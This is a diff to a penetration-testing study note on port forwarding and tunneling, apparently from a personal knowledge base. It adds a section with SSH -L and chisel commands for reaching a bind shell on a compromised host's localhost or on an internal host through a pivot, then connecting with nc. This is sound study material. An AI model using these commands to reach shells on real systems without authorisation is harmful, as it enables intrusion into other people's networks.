@@ -4,7 +4,7 @@ tags: [pivot, tool]
 # Port Forwarding & Tunneling
 
 > The concrete commands for SSH forwards, chisel, socat, and Windows tunneling.
-> Related: [[Pivoting MOC]] · [[Proxychains and SOCKS]]
+> Related: [[Pivoting MOC]] · [[Proxychains and SOCKS]] · [[Reverse and Bind Shells]]
 
 ## SSH tunneling (when you have SSH creds on the pivot)
 Read the flags as: **-L = pull remote→local, -R = push local→remote, -D = dynamic SOCKS.**
@@ -70,6 +70,16 @@ Great when proxychains' TCP-only limitation bites (e.g. you want SYN scans, UDP,
 ## Double pivot
 Chain tunnels: Kali → A → B → C. Set up SOCKS through A, then run a second chisel/ssh through B for C, and layer
 proxychains (or use Ligolo routes). Keep notes on which local port maps to which hop.
+
+## Reaching a bind shell through a forward
+A **bind shell** on an internal or firewalled host is often easier to reach than routing a reverse connection
+back out. Two common cases → [[Reverse and Bind Shells]]:
+```bash
+# Payload bound to the target's localhost only (127.0.0.1:4444) — forward to it, then nc your own localhost:
+ssh -L 4444:127.0.0.1:4444 user@pivot          # then on Kali: nc 127.0.0.1 4444
+# Deep host B listening on 4444, reached via the pivot:
+ssh -L 4444:10.10.20.5:4444 user@pivot          # or chisel  R:4444:10.10.20.5:4444
+```
 
 ## Pitfalls  #rabbit-hole
 - Wrong forward direction (`-L` vs `-R`) — think "who initiates and who can reach whom."
